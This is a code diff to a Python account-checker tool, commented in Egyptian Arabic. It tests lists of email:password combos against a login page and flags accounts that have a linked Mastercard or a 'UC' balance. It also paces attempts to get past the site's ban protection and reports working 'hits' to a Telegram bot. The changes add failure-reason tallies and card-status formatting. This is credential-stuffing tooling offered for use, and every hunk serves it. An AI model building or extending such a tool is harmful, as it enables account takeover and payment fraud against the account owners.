@@ -61,6 +61,10 @@ DELAY_BETWEEN_ACCOUNTS = int(os.environ.get("CHECK_DELAY", "25"))
 BAN_PAUSE_SECONDS = int(os.environ.get("BAN_PAUSE", "90"))
 
 
+def sanitize_field(val):
+    return re.sub(r"[\r\n\t]+", " ", str(val or "")).strip()
+
+
 def read_accounts(path):
     accounts = []
     with open(path, encoding="utf-8-sig") as f:
@@ -95,8 +99,8 @@ def check_card_linked(page):
         if has_mc:
             return "Mastercard"
         return "مفيش"
-    except Exception:
-        return "خطأ"
+    except Exception as e:
+        return f"خطأ ({type(e).__name__})"
 
 
 def check_account(page, email, password):
@@ -122,7 +126,7 @@ def check_account(page, email, password):
         except Exception:
             pass
         if "risk not allow" in body.lower():
-            return "محظور", "الموقع حظر المحاولة مؤقتاً", ""
+            return "محظور", "الموقع حظر المحاولة مؤقتاً (risk not allow)", ""
         tips = []
         for t in page.query_selector_all(".error-tips"):
             try:
@@ -182,6 +186,8 @@ def main():
                     status, note, uc = "مش شغال", f"خطأ أثناء التجربة: {type(e).__name__}", ""
                 if status == "محظور":
                     status, note = "مش شغال", "الموقع حظر المحاولة مؤقتاً"
+            note = sanitize_field(note)
+            uc = sanitize_field(uc)
             results.append((email, status, note, uc))
             print(f"RES\t{status}\t{email}\t{note}\t{uc}", flush=True)
             if i < len(accounts):
@@ -228,14 +234,31 @@ def build_source_bytes(accounts, source_file=None):
     return content.encode("utf-8")
 
 
+def format_card_status(card=""):
+    c = (card or "").strip()
+    if not c or c == "مفيش":
+        return "💳 بدون بطاقة"
+    if c.startswith("خطأ"):
+        return f"⚠️ {c}"
+    return f"💳 {c} 🔥"
+
+
 def format_hit_line(email, password, card="", uc=""):
     combo = f"{email}:{password}" if password else email
-    extras = []
-    if card and card not in ("مفيش", "خطأ"):
-        extras.append("بطاقة 🔥")
-    if extras:
-        combo += " | " + " | ".join(extras)
-    return combo
+    extras = [format_card_status(card)]
+    if uc:
+        extras.append(f"UC: {uc}")
+    return combo + " | " + " | ".join(extras)
+
+
+def format_reasons_summary(reasons: dict, limit: int = 6):
+    if not reasons:
+        return ""
+    sorted_items = sorted(reasons.items(), key=lambda x: x[1], reverse=True)[:limit]
+    lines = ["📌 أسباب الأخطاء:"]
+    for reason, count in sorted_items:
+        lines.append(f"• {reason}: {count}")
+    return "\n".join(lines)
 
 
 def get_target_admins(user_id):
@@ -350,11 +373,12 @@ async def read_worker(proc, state, refresh, error_tail, on_hit=None):
             continue
         if cols[0] == "RES" and len(cols) > 2:
             state["done"] += 1
+            email = cols[2]
+            note = cols[3] if len(cols) > 3 else ""
+            uc = cols[4] if len(cols) > 4 else ""
             if cols[1] == "شغال":
                 state["hits"] += 1
-                email = cols[2]
-                card = cols[3] if len(cols) > 3 else ""
-                uc = cols[4] if len(cols) > 4 else ""
+                card = note
                 if card:
                     state["card"][email] = card
                 if uc:
@@ -366,6 +390,9 @@ async def read_worker(proc, state, refresh, error_tail, on_hit=None):
                     await on_hit(hit_line)
             else:
                 state["bad"] += 1
+                reason = note or "سبب غير محدد"
+                state["reasons"][reason] = state["reasons"].get(reason, 0) + 1
+                state["bad_records"].append((email, cols[1], reason))
             await refresh()
         else:
             error_tail.append(line)
@@ -411,6 +438,8 @@ async def run_check(
         "card": {},
         "pwd_map": pwd_map,
         "hit_lines": [],
+        "reasons": {},
+        "bad_records": [],
     }
 
     def render(paused=False):
@@ -419,7 +448,11 @@ async def run_check(
             if paused
             else f"⏳ بيفحص... ({state['done']}/{total})"
         )
-        return f"{head}\n✅ شغال: {state['hits']} | ❌ مش شغال: {state['bad']}"
+        msg = f"{head}\n✅ شغال: {state['hits']} | ❌ مش شغال: {state['bad']}"
+        reasons_txt = format_reasons_summary(state["reasons"], limit=4)
+        if reasons_txt:
+            msg += f"\n{reasons_txt}"
+        return msg
 
     status_msg = await bot.send_message(chat_id, render())
 
@@ -491,6 +524,8 @@ async def run_check(
                             cols = raw_line.rstrip("\n").split("\t")
                             if len(cols) > 1 and cols[1] == "شغال":
                                 hits_emails.add(cols[0])
+                                if len(cols) > 2 and cols[0] not in state["card"]:
+                                    state["card"][cols[0]] = cols[2]
                 except FileNotFoundError:
                     ok = False
 
@@ -504,11 +539,16 @@ async def run_check(
             )
             return
 
+        final_summary = (
+            f"✅ خلص الفحص ({total}/{total})\n"
+            f"شغال: {state['hits']} | مش شغال: {state['bad']}"
+        )
+        reasons_txt = format_reasons_summary(state["reasons"], limit=8)
+        if reasons_txt:
+            final_summary += f"\n{reasons_txt}"
+
         try:
-            await status_msg.edit_text(
-                f"✅ خلص الفحص ({total}/{total})\n"
-                f"شغال: {state['hits']} | مش شغال: {state['bad']}"
-            )
+            await status_msg.edit_text(final_summary)
         except Exception:
             pass
 
